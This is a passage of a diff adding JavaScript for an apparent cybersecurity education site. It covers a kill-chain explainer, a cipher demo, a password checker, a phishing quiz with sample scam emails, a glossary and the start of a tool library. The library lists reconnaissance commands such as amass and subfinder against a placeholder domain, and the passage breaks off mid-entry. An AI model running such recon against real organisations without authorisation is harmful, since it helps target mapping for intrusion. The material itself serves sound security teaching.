+    body: 'The implant "phones home" to an attacker-controlled server so the attacker can issue commands and exfiltrate data. Often disguised as normal HTTPS traffic to blend in.',
+    defend: 'Network monitoring, DNS filtering, egress controls, and detecting unusual outbound connections — especially to new or unknown destinations.' },
+  { title: 'Actions on Objectives',
+    body: 'The attacker achieves their actual goal: stealing data, encrypting files for ransom, moving laterally to other systems, or sabotaging operations. Everything before this was just preparation.',
+    defend: 'Data-loss prevention, segmentation, backups, and rapid incident response. The earlier in the chain you break it, the cheaper it is to recover.' }
+];
+const kcSteps  = document.getElementById('kcSteps');
+const kcDetail = document.getElementById('kcDetail');
+function renderKC(i) {
+  const stage = KC[i];
+  kcDetail.innerHTML = `
+    <h3>Stage ${i + 1} — ${stage.title}</h3>
+    <p>${stage.body}</p>
+    <div class="kc-defend"><strong>🛡️ Break the chain:</strong> ${stage.defend}</div>
+  `;
+  kcSteps.querySelectorAll('.kc-step').forEach((btn, idx) => {
+    btn.classList.toggle('active', idx === i);
+  });
+}
+kcSteps.addEventListener('click', (e) => {
+  const btn = e.target.closest('.kc-step');
+  if (btn) renderKC(+btn.dataset.step);
+});
+renderKC(0);
+
+/* =========================================================
+   3. Crypto Lab
+   ========================================================= */
+const plainText   = document.getElementById('plainText');
+const cipherText  = document.getElementById('cipherText');
+const shiftSlider = document.getElementById('shiftSlider');
+const shiftVal    = document.getElementById('shiftVal');
+const cipherAlpha = document.getElementById('cipherAlphabet');
+function caesar(text, shift) {
+  return text.replace(/[a-zA-Z]/g, ch => {
+    const base = ch <= 'Z' ? 65 : 97;
+    return String.fromCharCode(((ch.charCodeAt(0) - base + shift) % 26 + 26) % 26 + base);
+  });
+}
+function shiftedAlphabet(shift) {
+  const A = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
+  return A.slice(shift) + A.slice(0, shift);
+}
+function updateCrypto() {
+  const shift = +shiftSlider.value;
+  shiftVal.textContent = shift;
+  cipherText.value = caesar(plainText.value, shift);
+  cipherAlpha.textContent = shiftedAlphabet(shift);
+}
+plainText.addEventListener('input', updateCrypto);
+shiftSlider.addEventListener('input', updateCrypto);
+updateCrypto();
+
+/* =========================================================
+   4. Password strength analyser
+   ========================================================= */
+const pwInput    = document.getElementById('pwInput');
+const pwToggle   = document.getElementById('pwToggle');
+const pwMeter    = document.getElementById('pwMeter').querySelectorAll('span');
+const pwStrength = document.getElementById('pwStrength');
+const pwTime     = document.getElementById('pwTime');
+const pwTips     = document.getElementById('pwTips');
+pwToggle.addEventListener('click', () => {
+  const isHidden = pwInput.type === 'password';
+  pwInput.type = isHidden ? 'text' : 'password';
+  pwToggle.textContent = isHidden ? '🙈' : '👁';
+});
+const CHAR_SETS = [
+  { re: /[a-z]/,        size: 26, label: 'lowercase letters' },
+  { re: /[A-Z]/,        size: 26, label: 'uppercase letters' },
+  { re: /[0-9]/,        size: 10, label: 'numbers' },
+  { re: /[^A-Za-z0-9]/, size: 33, label: 'symbols' }
+];
+const COMMON_PATTERNS = ['password','123456','123456789','qwerty','abc123','letmein','admin','welcome','monkey','dragon','iloveyou','sunshine','princess','football','master','login','passw0rd','111111','000000','qwertyuiop'];
+function analysePassword(pw) {
+  const len = pw.length;
+  if (len === 0) return { score: 0, label: '—', color: '#93a6c2', entropy: 0, tips: [], crackTime: '' };
+  let charset = 0;
+  const has = {};
+  CHAR_SETS.forEach(set => {
+    has[set.label] = set.re.test(pw);
+    if (has[set.label]) charset += set.size;
+  });
+  if (charset === 0) charset = 26;
+  let entropy = len * Math.log2(charset);
+  const lower = pw.toLowerCase();
+  if (COMMON_PATTERNS.some(p => lower.includes(p))) entropy -= 22;
+  if (/^(.)\1+$/.test(pw)) entropy -= 18;
+  if (/(.)\1{2,}/.test(pw)) entropy -= 8;
+  if (/^(19|20)\d{2}$/.test(pw)) entropy -= 14;
+  if (/^\d+$/.test(pw)) entropy -= 6;
+  if (/(012|123|234|345|456|567|678|789|890|abc|bcd|cde|qwe|wer|ert)/i.test(pw)) entropy -= 8;
+  entropy = Math.max(0, entropy);
+  const seconds = Math.pow(2, entropy) / 1e10;
+  const crackTime = humanTime(seconds);
+  let level, label, color;
+  if (entropy < 28)      { level = 1; label = 'Very weak';   color = '#f87171'; }
+  else if (entropy < 40) { level = 2; label = 'Weak';        color = '#fb923c'; }
+  else if (entropy < 60) { level = 3; label = 'Fair';        color = '#fbbf24'; }
+  else if (entropy < 80) { level = 4; label = 'Strong';      color = '#34d399'; }
+  else                   { level = 5; label = 'Very strong'; color = '#22d3ee'; }
+  const checks = [
+    { ok: len >= 12,                                          text: 'Use at least 12 characters (16+ is better).' },
+    { ok: has['lowercase letters'] && has['uppercase letters'], text: 'Mix uppercase and lowercase letters.' },
+    { ok: has['numbers'],                                     text: 'Include at least one number.' },
+    { ok: has['symbols'],                                     text: 'Include at least one symbol (!@#$…).' },
+    { ok: !COMMON_PATTERNS.some(p => lower.includes(p)),      text: 'Avoid common words like "password" or "qwerty".' },
+    { ok: !/(.)\1{2,}/.test(pw),                              text: 'Avoid repeating the same character three or more times.' }
+  ];
+  const failing = checks.filter(c => !c.ok);
+  const tips = failing.length ? failing : [{ ok: true, text: 'Excellent — this password meets every basic check.' }];
+  return { score: level, label, color, entropy, tips, crackTime };
+}
+function humanTime(seconds) {
+  if (!isFinite(seconds) || seconds > 3.15e9) return 'centuries';
+  if (seconds < 1)      return 'instantly';
+  if (seconds < 60)     return Math.round(seconds) + ' seconds';
+  if (seconds < 3600)   return Math.round(seconds / 60) + ' minutes';
+  if (seconds < 86400)  return Math.round(seconds / 3600) + ' hours';
+  if (seconds < 3.15e7) return Math.round(seconds / 86400) + ' days';
+  if (seconds < 3.15e9) return Math.round(seconds / 3.15e7) + ' years';
+  return 'centuries';
+}
+function renderPassword() {
+  const r = analysePassword(pwInput.value);
+  pwMeter.forEach((bar, i) => { bar.style.background = i < r.score ? r.color : '#16223a'; });
+  pwStrength.textContent = r.label;
+  pwStrength.style.color = r.color;
+  pwTime.textContent = r.score === 0 ? '' : 'Estimated offline crack time: ' + r.crackTime;
+  pwTips.innerHTML = r.tips.map(t => `<li class="${t.ok ? 'ok' : ''}">${t.text}</li>`).join('');
+}
+pwInput.addEventListener('input', renderPassword);
+renderPassword();
+
+/* =========================================================
+   5. Risk matrix
+   ========================================================= */
+const likSlider = document.getElementById('likSlider');
+const impSlider = document.getElementById('impSlider');
+const likVal    = document.getElementById('likVal');
+const impVal    = document.getElementById('impVal');
+const riskScore = document.getElementById('riskScore');
+const riskLabel = document.getElementById('riskLabel');
+const riskGrid  = document.getElementById('riskGrid');
+function riskColor(score) {
+  if (score <= 4)  return { bg: 'rgba(52,211,153,.22)',  fg: '#34d399', label: 'Low risk' };
+  if (score <= 9)  return { bg: 'rgba(251,191,36,.22)',  fg: '#fbbf24', label: 'Medium risk' };
+  if (score <= 15) return { bg: 'rgba(251,146,60,.25)',  fg: '#fb923c', label: 'High risk' };
+  return              { bg: 'rgba(248,113,113,.25)', fg: '#f87171', label: 'Critical risk' };
+}
+(function buildRiskGrid() {
+  for (let lik = 5; lik >= 1; lik--) {
+    for (let imp = 1; imp <= 5; imp++) {
+      const score = lik * imp;
+      const c = riskColor(score);
+      const cell = document.createElement('div');
+      cell.className = 'risk-cell';
+      cell.textContent = score;
+      cell.style.background = c.bg;
+      cell.style.color = c.fg;
+      cell.dataset.lik = lik;
+      cell.dataset.imp = imp;
+      riskGrid.appendChild(cell);
+    }
+  }
+})();
+function updateRisk() {
+  const lik = +likSlider.value;
+  const imp = +impSlider.value;
+  const score = lik * imp;
+  const c = riskColor(score);
+  likVal.textContent = lik;
+  impVal.textContent = imp;
+  riskScore.textContent = score;
+  riskScore.style.color = c.fg;
+  riskLabel.textContent = c.label;
+  riskLabel.style.color = c.fg;
+  riskGrid.querySelectorAll('.risk-cell').forEach(cell => {
+    cell.classList.toggle('active', +cell.dataset.lik === lik && +cell.dataset.imp === imp);
+  });
+}
+likSlider.addEventListener('input', updateRisk);
+impSlider.addEventListener('input', updateRisk);
+updateRisk();
+
+/* =========================================================
+   6. Phishing quiz
+   ========================================================= */
+const QUIZ = [
+  { from:'security@paypa1-support.com', subject:'URGENT: Your account will be suspended in 24 hours',
+    body:'Dear valued customer,\n\nWe detected unusual activity on your account. To avoid permanent suspension, you must confirm your identity immediately by clicking the link below and entering your full card details.\n\nFailure to respond within 24 hours will result in account closure.\n\nPayPal Security Team',
+    phishing:true,
+    why:'The domain is "paypa1-support.com" — note the numeral 1 replacing the letter L. PayPal would never ask for full card details by email, and artificial urgency ("24 hours") is a classic pressure tactic.' },
+  { from:'no-reply@github.com', subject:'A new SSH key was added to your account',
+    body:'Hi there,\n\nA new SSH key was added to your account at 14:22 UTC.\n\nIf this was you, no action is needed. If not, please review your security settings and revoke the key.\n\n— The GitHub Team',
+    phishing:false,
+    why:'This is a standard transactional notification. It comes from a legitimate domain, contains no link demanding credentials, and tells you to go to the site yourself if something is wrong. That is exactly how a real notification should behave.' },
+  { from:'hr-department@company-portal.net', subject:'Updated salary structure — please review',
+    body:'Dear Employee,\n\nPlease find attached the updated salary structure for the coming year. Kindly open the attached document and sign in with your company credentials to confirm receipt.\n\nRegards,\nHR Department',
+    phishing:true,
+    why:'The sender domain doesn\'t match the company. Salary documents are irresistible bait, and asking you to "sign in with your company credentials" to open an attachment is a credential-harvesting trap. Verify with HR through a known internal channel.' },
+  { from:'billing@netflix.com', subject:'Your monthly receipt',
+    body:'Your payment of $15.99 was processed successfully.\n\nPlan: Standard\nNext billing date: 12 March\n\nYou can view your billing history by signing in to your account at netflix.com.',
+    phishing:false,
+    why:'The domain is correct, there is no urgency, no attachment, and no link asking you to log in directly from the email — it simply points you to the site. Routine receipts look like this.' },
+  { from:'it-support@yourcompany-helpdesk.com', subject:'Password expiry notice — action required',
+    body:'Hello,\n\nYour password expires today. To keep your current password, click here and verify your credentials.\n\nIT Support Desk',
+    phishing:true,
+    why:'The domain is external ("yourcompany-helpdesk.com"), not your company\'s actual domain. "Click here to keep your password" is a fabricated scenario designed to make you hand over credentials. Real IT never asks for your password.' },
+  { from:'notifications@linkedin.com', subject:'You have 3 new connection requests',
+    body:'You have 3 pending connection requests waiting for your response.\n\nView them by signing in to LinkedIn.',
+    phishing:false,
+    why:'This is a normal engagement notification with no pressure, no credential request inside the email, and a legitimate sender domain. The safest habit remains: open the site yourself rather than clicking through.' }
+];
+let quizIndex = 0, quizScore = 0, quizAnswered = false;
+const quizProgress = document.getElementById('quizProgress');
+const emailMock    = document.getElementById('emailMock');
+const btnPhish     = document.getElementById('btnPhish');
+const btnLegit     = document.getElementById('btnLegit');
+const quizFeedback = document.getElementById('quizFeedback');
+function escapeHTML(str) {
+  return String(str).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;');
+}
+function renderQuestion() {
+  const q = QUIZ[quizIndex];
+  quizAnswered = false;
+  quizProgress.textContent = `Question ${quizIndex + 1} of ${QUIZ.length}`;
+  emailMock.innerHTML = `
+    <div class="row"><span class="k">From</span><span class="v">${escapeHTML(q.from)}</span></div>
+    <div class="row"><span class="k">Subject</span><span class="v">${escapeHTML(q.subject)}</span></div>
+    <div class="body">${escapeHTML(q.body)}</div>
+  `;
+  quizFeedback.className = 'quiz-feedback';
+  quizFeedback.innerHTML = '';
+  btnPhish.style.display = '';
+  btnLegit.style.display = '';
+  btnPhish.disabled = false;
+  btnLegit.disabled = false;
+}
+function answerQuiz(userSaysPhishing) {
+  if (quizAnswered) return;
+  quizAnswered = true;
+  const q = QUIZ[quizIndex];
+  const correct = userSaysPhishing === q.phishing;
+  if (correct) quizScore++;
+  quizFeedback.className = 'quiz-feedback show ' + (correct ? 'correct' : 'wrong');
+  quizFeedback.innerHTML = `
+    <strong>${correct ? '✓ Correct' : '✗ Not quite'}</strong>
+    ${q.phishing ? 'This message <em>is</em> a phishing attempt. ' : 'This message is actually legitimate. '}
+    ${escapeHTML(q.why)}
+  `;
+  btnPhish.style.display = 'none';
+  btnLegit.style.display = 'none';
+  const next = document.createElement('button');
+  next.className = 'btn btn-primary';
+  next.style.marginTop = '16px';
+  next.textContent = quizIndex < QUIZ.length - 1 ? 'Next question →' : 'See my score →';
+  next.addEventListener('click', () => {
+    quizIndex++;
+    if (quizIndex < QUIZ.length) renderQuestion();
+    else renderResults();
+  });
+  quizFeedback.appendChild(next);
+}
+function renderResults() {
+  const pct = Math.round((quizScore / QUIZ.length) * 100);
+  let verdict;
+  if (pct === 100)    verdict = 'Outstanding. You have a genuinely sharp eye for social engineering.';
+  else if (pct >= 70) verdict = 'Good instincts. Review the ones you missed and you\'ll be very hard to phish.';
+  else if (pct >= 40) verdict = 'You\'re getting there. Focus on checking sender domains and spotting urgency cues.';
+  else                verdict = 'Phishing is designed to fool everyone. Slow down, check the domain, and verify through a second channel.';
+  quizProgress.textContent = 'Quiz complete';
+  emailMock.innerHTML = '';
+  quizFeedback.className = 'quiz-feedback show correct';
+  quizFeedback.innerHTML = `
+    <div class="quiz-done">
+      <div class="quiz-score">${quizScore} / ${QUIZ.length}</div>
+      <p style="color: var(--muted); margin: 0 0 18px;">${verdict}</p>
+      <button class="btn btn-primary" id="retryQuiz">Try again</button>
+    </div>
+  `;
+  document.getElementById('retryQuiz').addEventListener('click', () => {
+    quizIndex = 0; quizScore = 0; renderQuestion();
+  });
+}
+btnPhish.addEventListener('click', () => answerQuiz(true));
+btnLegit.addEventListener('click', () => answerQuiz(false));
+renderQuestion();
+
+/* =========================================================
+   7. Checklist
+   ========================================================= */
+const checklist     = document.getElementById('checklist');
+const progressFill  = document.getElementById('progressFill');
+const progressLabel = document.getElementById('progressLabel');
+const STORAGE_KEY   = 'cybersafe_checklist_v1';
+function loadChecklist() {
+  let saved = {};
+  try { saved = JSON.parse(localStorage.getItem(STORAGE_KEY) || '{}'); } catch (e) { saved = {}; }
+  checklist.querySelectorAll('input[type="checkbox"]').forEach(box => {
+    if (saved[box.dataset.id]) {
+      box.checked = true;
+      box.closest('li').classList.add('done');
+    }
+  });
+  updateProgress();
+}
+function saveChecklist() {
+  const state = {};
+  checklist.querySelectorAll('input[type="checkbox"]').forEach(box => { state[box.dataset.id] = box.checked; });
+  try { localStorage.setItem(STORAGE_KEY, JSON.stringify(state)); } catch (e) {}
+}
+function updateProgress() {
+  const boxes = checklist.querySelectorAll('input[type="checkbox"]');
+  const done = [...boxes].filter(b => b.checked).length;
+  const pct = Math.round((done / boxes.length) * 100);
+  progressFill.style.width = pct + '%';
+  progressLabel.textContent = done === boxes.length
+    ? `All ${boxes.length} complete — you're in great shape. 🎉`
+    : `${done} of ${boxes.length} complete`;
+}
+checklist.addEventListener('change', (e) => {
+  if (e.target.type === 'checkbox') {
+    e.target.closest('li').classList.toggle('done', e.target.checked);
+    saveChecklist();
+    updateProgress();
+  }
+});
+loadChecklist();
+
+/* =========================================================
+   8. Certificate
+   ========================================================= */
+const certNameInput = document.getElementById('certNameInput');
+const certNameOut   = document.getElementById('certNameOut');
+const certGenBtn    = document.getElementById('certGenBtn');
+const certPrintBtn  = document.getElementById('certPrintBtn');
+certGenBtn.addEventListener('click', () => {
+  const name = certNameInput.value.trim();
+  certNameOut.textContent = name || 'Your Name Here';
+});
+certPrintBtn.addEventListener('click', () => {
+  if (certNameOut.textContent === 'Your Name Here') {
+    const name = certNameInput.value.trim();
+    if (name) certNameOut.textContent = name;
+  }
+  window.print();
+});
+
+/* =========================================================
+   9. Reference tabs + glossary
+   ========================================================= */
+document.querySelectorAll('.tab-btn').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+    document.querySelectorAll('.tab-panel').forEach(p => p.classList.remove('active'));
+    btn.classList.add('active');
+    document.getElementById('tab-' + btn.dataset.tab).classList.add('active');
+  });
+});
+const GLOSSARY = [
+  { term: 'Authentication',      def: 'The process of proving who you are — usually with a password, a security key, or biometrics.' },
+  { term: 'Authorisation',       def: 'Deciding what an authenticated user is allowed to do. Authentication answers "who are you?", authorisation answers "what can you do?".' },
+  { term: 'Encryption',          def: 'Transforming readable data (plaintext) into unreadable data (ciphertext) using a key, so only someone with the key can reverse it.' },
+  { term: 'Hashing',             def: 'A one-way function that turns any input into a fixed-length fingerprint. Used for password storage and integrity checks. You can\'t "decrypt" a hash.' },
+  { term: 'MFA',                 def: 'Multi-factor authentication. Requires two or more independent proofs of identity — something you know, have, or are.' },
+  { term: 'VPN',                 def: 'Virtual Private Network. Creates an encrypted tunnel between your device and a VPN server, hiding your traffic from the local network.' },
+  { term: 'Firewall',            def: 'A network control that allows or blocks traffic based on rules — typically source, destination, port and protocol.' },
+  { term: 'Malware',             def: 'Any software designed to cause harm: viruses, worms, trojans, spyware, ransomware, adware.' },
+  { term: 'Phishing',            def: 'A social-engineering attack that impersonates a trusted entity to trick you into revealing credentials, installing malware, or transferring money.' },
+  { term: 'Ransomware',          def: 'Malware that encrypts files and demands payment for the decryption key. Modern variants also steal data and threaten to leak it.' },
+  { term: 'Zero-day',            def: 'A vulnerability that is unknown to the vendor, so no patch exists yet. Attackers using it have an "advantage of zero days".' },
+  { term: 'Exploit',             def: 'Code or a technique that takes advantage of a vulnerability to achieve an unintended effect — typically code execution.' },
+  { term: 'Payload',             def: 'The part of an attack that actually does something malicious — encrypting files, opening a backdoor, stealing data.' },
+  { term: 'CVE',                 def: 'Common Vulnerabilities and Exposures. A public catalogue of known vulnerabilities, each with a unique ID like CVE-2021-44228.' },
+  { term: 'SOC',                 def: 'Security Operations Centre. The team that monitors, detects and responds to security incidents around the clock.' },
+  { term: 'SIEM',                def: 'Security Information and Event Management. A platform that collects logs from many systems and correlates them to detect attacks.' },
+  { term: 'EDR',                 def: 'Endpoint Detection and Response. Software installed on devices that monitors behaviour, detects threats, and allows remote investigation.' },
+  { term: 'Penetration testing', def: 'Authorised simulated attacks on a system to find vulnerabilities before real attackers do.' },
+  { term: 'Social engineering',  def: 'Manipulating people into revealing information or performing actions — phishing, pretexting, impersonation, tailgating.' },
+  { term: 'Data breach',         def: 'An incident where confidential data is accessed, disclosed, altered, or destroyed without authorisation.' },
+  { term: 'HTTPS',               def: 'HTTP over TLS. Encrypts web traffic between browser and server so eavesdroppers can\'t read or tamper with it.' },
+  { term: 'TLS',                 def: 'Transport Layer Security — the protocol that provides encrypted, authenticated connections on the internet (the successor to SSL).' },
+  { term: 'Certificate',         def: 'A digital document issued by a Certificate Authority that binds a public key to an identity. It\'s what makes HTTPS trustworthy.' },
+  { term: 'Public key cryptography', def: 'An encryption scheme using a key pair: a public key anyone can use to encrypt to you, and a private key only you have to decrypt.' },
+  { term: 'Least privilege',     def: 'The principle that users, applications and processes should have only the minimum access needed to do their job.' },
+  { term: 'Supply chain attack', def: 'Compromising a trusted supplier or vendor to reach their customers — as in the SolarWinds or Target breaches.' }
+];
+const glossaryList = document.getElementById('glossaryList');
+const glossarySearch = document.getElementById('glossarySearch');
+function renderGlossary(filter = '') {
+  const q = filter.trim().toLowerCase();
+  const items = GLOSSARY.filter(g =>
+    !q || g.term.toLowerCase().includes(q) || g.def.toLowerCase().includes(q)
+  );
+  glossaryList.innerHTML = items.length
+    ? items.map(g => `<div class="glossary-item"><div class="glossary-term">${g.term}</div><div class="glossary-def">${g.def}</div></div>`).join('')
+    : `<div class="glossary-item"><div class="glossary-def">No matching terms. Try a different search.</div></div>`;
+}
+glossarySearch.addEventListener('input', e => renderGlossary(e.target.value));
+renderGlossary();
+
+/* =========================================================
+   10. GitHub Learning Hub
+   ========================================================= */
+const HUB_REPOS = [
+  { name:'brootware/awesome-cyber-security-university', icon:'🎓', cat:'curated', stars:'3.9k',
+    desc:'A curated list of free educational resources focused on learning by doing. Structured as a 6-part curriculum: pre-security, beginner red team, beginner blue team, bonus CTF practice, latest CVEs, and hard rooms.',
+    tags:['curriculum','free','red-team','blue-team'],
+    url:'https://github.com/brootware/awesome-cyber-security-university' },
+  { name:'The-Art-of-Hacking/h4cker', icon:'📚', cat:'curated', stars:'30.8k',
+    desc:'Thousands of cybersecurity and AI security resources for study, labs, and authorized testing. Covers offensive security, DFIR, threat hunting, cloud security, cryptography, certifications, and more — curated by Omar Santos.',
+    tags:['huge','reference','ai-security','certifications'],
+    url:'https://github.com/The-Art-of-Hacking/h4cker' },
+  { name:'joe-shenouda/awesome-cyber-skills', icon:'🛠️', cat:'curated', stars:'4.7k',
+    desc:'A curated list of hacking environments where you can train your cyber skills legally and safely. A gateway to practice ranges, vulnerable VMs, and hands-on platforms.',
+    tags:['practice','legal','environments'],
+    url:'https://github.com/joe-shenouda/awesome-cyber-skills' },
+  { name:'fabacab/awesome-cybersecurity-blueteam', icon:'🛡️', cat:'curated', stars:'5.7k',
+    desc:'A comprehensive, community-curated collection of defensive resources, tools, frameworks, and best practices for incident response and DFIR teams. Essential for anyone on the blue team.',
+    tags:['defensive','dfir','incident-response'],
+    url:'https://github.com/fabacab/awesome-cybersecurity-blueteam' },
+  { name:'infosecn1nja/Red-Teaming-Toolkit', icon:'⚔️', cat:'curated', stars:'10.9k',
+    desc:'A living list of cutting-edge open-source offensive tools spanning reconnaissance, initial access, persistence, lateral movement, exfiltration, and more. For adversary simulation and threat hunting.',
+    tags:['red-team','offensive','adversary-simulation'],
+    url:'https://github.com/infosecn1nja/Red-Teaming-Toolkit' },
+  { name:'OWASP Juice Shop', icon:'🧃', cat:'labs', stars:'11k+',
+    desc:'The most widely used deliberately vulnerable web application in the security community. Contains 100+ security challenges covering every OWASP Top 10 category, with a built-in scoreboard and hint system.',
+    tags:['web-security','owasp','ctf-style'],
+    url:'https://github.com/juice-shop/juice-shop' },
+  { name:'CarterPerez-dev/Cybersecurity-Projects', icon:'🔬', cat:'labs', stars:'10.6k',
+    desc:'70 hands-on cybersecurity projects with full source code, organized into four tiers: Foundations (pre-beginner), Beginner, Intermediate, and Advanced. Includes hash identifiers, HTTP header scanners, password managers, and more.',
+    tags:['projects','python','portfolio'],
+    url:'https://github.com/CarterPerez-dev/Cybersecurity-Projects' },
+  { name:'stratosphereips/stratocyberlab', icon:'🧪', cat:'labs', stars:'168',
+    desc:'A Cyber Range to learn hacking (both attacking and defending) techniques locally on your computer. A self-contained lab environment for safe experimentation.',
+    tags:['cyber-range','local','attack-defense'],
+    url:'https://github.com/stratosphereips/stratocyberlab' },
+  { name:'devploit/awesome-ctf-resources', icon:'🚩', cat:'labs', stars:'823',
+    desc:'A comprehensive list of Capture The Flag frameworks, libraries, resources and software for beginners and experienced CTF players. Covers cryptography, forensics, web, reversing, and more.',
+    tags:['ctf','competitions','writeups'],
+    url:'https://github.com/devploit/awesome-ctf-resources' },
+  { name:'farhanashrafdev/90DaysOfCyberSecurity', icon:'📅', cat:'roadmap', stars:'22.1k',
+    desc:'A structured 90-day self-paced study plan covering Network+, Security+, Linux, Python, traffic analysis, Git, ELK, cloud platforms, and ethical hacking. Includes daily tasks, tutorials, and reading materials.',
+    tags:['90-day','study-plan','certifications'],
+    url:'https://github.com/farhanashrafdev/90DaysOfCyberSecurity' },
+  { name:'securitycipher/penetration-testing-roadmap', icon:'🗺️', cat:'roadmap', stars:'355',
+    desc:'A structured learning path from zero to junior penetration tester — foundations, web security, infrastructure, specialization, then labs and certifications. Each phase has estimated time commitments and curated resources.',
+    tags:['pentesting','phases','career-path'],
+    url:'https://github.com/securitycipher/penetration-testing-roadmap' },
+  { name:'shyambalaji27/CyberLab', icon:'🖥️', cat:'interactive', stars:'3',
+    desc:'A modern, browser-based cybersecurity learning platform with learning modules, simulated security labs, challenges, quizzes, and a gamified XP-based progression system. Frontend-only — deployable on GitHub Pages.',
+    tags:['browser-based','gamified','labs'],
+    url:'https://github.com/shyambalaji27/CyberLab' },
+  { name:'Science-wizard/Cybernexus', icon:'🌌', cat:'interactive', stars:'0',
+    desc:'A premium, dark-futuristic cybersecurity university in the browser — 39 modules, 17 interactive labs (packet journey, DNS, TLS handshakes, RSA, Diffie–Hellman, SQLi/XSS, SOC log triage), case studies, and mastery assessments.',
+    tags:['comprehensive','browser','visualizations'],
+    url:'https://github.com/Science-wizard/Cybernexus' },
+  { name:'omerisrar/cyber-toolkit', icon:'🔧', cat:'tools', stars:'—',
+    desc:'A Python-based cybersecurity toolkit with network scanner, port scanner, subdomain finder, HTTP header analyzer, and hash tool. Designed for learning how common security utilities work in real systems.',
+    tags:['python','networking','learning'],
+    url:'https://github.com/omerisrar/cyber-toolkit' }
+];
+const hubGrid = document.getElementById('hubGrid');
+const hubFilters = document.getElementById('hubFilters');
+const featuredRepo = document.getElementById('featuredRepo');
+let hubCategory = 'all';
+function renderHub() {
+  const filtered = hubCategory === 'all' ? HUB_REPOS : HUB_REPOS.filter(r => r.cat === hubCategory);
+  hubGrid.innerHTML = filtered.map(r => `
+    <div class="hub-card">
+      <div class="hc-top">
+        <span class="hc-icon">${r.icon}</span>
+        <div class="hc-name"><a href="${r.url}" target="_blank" rel="noopener noreferrer">${r.name}</a></div>
+        <span class="hc-stars">★ ${r.stars}</span>
+      </div>
+      <p class="hc-desc">${r.desc}</p>
+      <div class="hc-tags">${r.tags.map(t => `<span class="hc-tag">${t}</span>`).join('')}</div>
+    </div>
+  `).join('');
+}
+function renderFeatured() {
+  const r = HUB_REPOS[Math.floor(Math.random() * HUB_REPOS.length)];
+  featuredRepo.innerHTML = `
+    <div class="fr-icon">${r.icon}</div>
+    <div class="fr-body">
+      <div class="fr-label">Featured repository</div>
+      <div class="fr-name">${r.name}</div>
+      <div class="fr-desc">${r.desc}</div>
+      <div class="fr-meta">
+        <span class="fr-stars">★ ${r.stars} stars</span>
+        <span>${r.tags.join(' · ')}</span>
+      </div>
+      <a class="fr-link" href="${r.url}" target="_blank" rel="noopener noreferrer">View on GitHub →</a>
+    </div>
+  `;
+}
+hubFilters.addEventListener('click', (e) => {
+  const btn = e.target.closest('.hub-filter');
+  if (!btn) return;
+  hubFilters.querySelectorAll('.hub-filter').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
+  hubCategory = btn.dataset.cat;
+  renderHub();
+});
+renderHub();
+renderFeatured();
+
+/* =========================================================
+   11. Kali downloads
+   ========================================================= */
+const KALI_DOWNLOADS = [
+  { icon:'💿', title:'Installer Image',
+    desc:'The recommended image for a full installation on bare metal or a virtual machine. Contains a local copy of the tools so you can install offline.',
+    best:'Best for: dedicated machines and VMs' },
+  { icon:'⚡', title:'Live Image',
+    desc:'Boot Kali directly from a USB drive without installing anything. You can also install from it, but with fewer customisation options.',
+    best:'Best for: trying Kali without commitment' },
+  { icon:'🖥️', title:'Virtual Machines',
+    desc:'Pre-built images for VMware and VirtualBox. Import and boot — no installation required. Snapshots let you roll back after experiments.',
+    best:'Best for: safe, isolated practice' },
+  { icon:'📦', title:'WSL (Windows Subsystem for Linux)',
+    desc:'Run Kali tools inside Windows without a full VM. Uses the WSL framework — userland tools only, no custom kernel.',
+    best:'Best for: Windows users who want a lightweight option' },
+  { icon:'🐳', title:'Containers (Docker / LXD)',
+    desc:'Access the Kali toolset with minimal overhead. No custom kernel and no direct hardware access, but extremely fast to spin up.',
+    best:'Best for: quick access to specific tools' },
+  { icon:'☁️', title:'Cloud Images',
+    desc:'Hosting providers offer Kali pre-installed. Fast deployment, but provider costs apply and the kernel is not always customised.',
+    best:'Best for: remote or collaborative labs' },
+  { icon:'📱', title:'Kali NetHunter',
+    desc:'A mobile penetration-testing platform for Android devices. Includes an app store, container, and KeX desktop experience.',
+    best:'Best for: on-the-go testing (requires root)' },
+  { icon:'🔧', title:'ARM Images',
+    desc:'Runs on Raspberry Pi, ARM laptops, and other single-board computers. Lightweight and inexpensive.',
+    best:'Best for: embedded devices and portable labs' }
+];
+document.getElementById('kaliDownloads').innerHTML = KALI_DOWNLOADS.map(d => `
+  <div class="kali-card">
+    <div class="kc-icon">${d.icon}</div>
+    <div class="kc-title">${d.title}</div>
+    <p class="kc-desc">${d.desc}</p>
+    <div class="kc-best">${d.best}</div>
+  </div>
+`).join('');
+
+/* =========================================================
+   12. Tools Command Library (60+ tools, 14 categories)
+   ========================================================= */
+const HT_TOOLS = [
+  // RECON
+  { name:'amass', cat:'recon', label:'Recon',
+    desc:'In-depth attack surface mapping and asset discovery. Enumerates subdomains, ASNs, and associated infrastructure.',
+    cmds:[
+      { cmd:'amass enum -passive -d target.com -o amass_passive.txt', note:'Passive subdomain enumeration using public data sources.' },
+      { cmd:'amass intel -org "Target Company" -src', note:'Discover root domains owned by an organization.' }
+    ] },
+  { name:'subfinder', cat:'recon', label:'Recon',
+    desc:'A fast passive subdomain enumeration tool. Queries dozens of public sources without touching the target directly.',
+    cmds:[{ cmd:'subfinder -d target.com -silent -o subfinder.txt', note:'Enumerate subdomains for a target domain.' }] },
+  { name:'theHarvester', cat:'recon', label:'Recon',
+    desc:'OSINT gathering tool for emails, subdomains, hosts, employee names, and open ports from public sources.',
+    cmds:[{ cmd:'theHarvester -d target.com -b all -l 500', note:'Gather emails, hosts, and subdomains using all available sources.' }] },
+  { name:'dnsgen', cat:'recon', label:'Recon',
+    desc:'Generates domain name permutations for brute-force discovery. Useful when you know a naming pattern.',
+    cmds:[{ cmd:'cat domains.txt | dnsgen - | httprobe > permuted.txt', note:'Generate permutations and filter for live hosts.' }] },
+  { name:'assetfinder', cat:'recon', label:'Recon',
+    desc:'Finds related domains and subdomains from public sources. Lightweight and fast.',
+    cmds:[{ cmd:'assetfinder --subs-only target.com', note:'List subdomains only, excluding the root domain.' }] },
+  { name:'dmitry', cat:'recon', label:'Recon',
+    desc:'A deepmagic information gathering tool. Can perform whois lookups, subdomain searches, email harvesting, and port scans.',
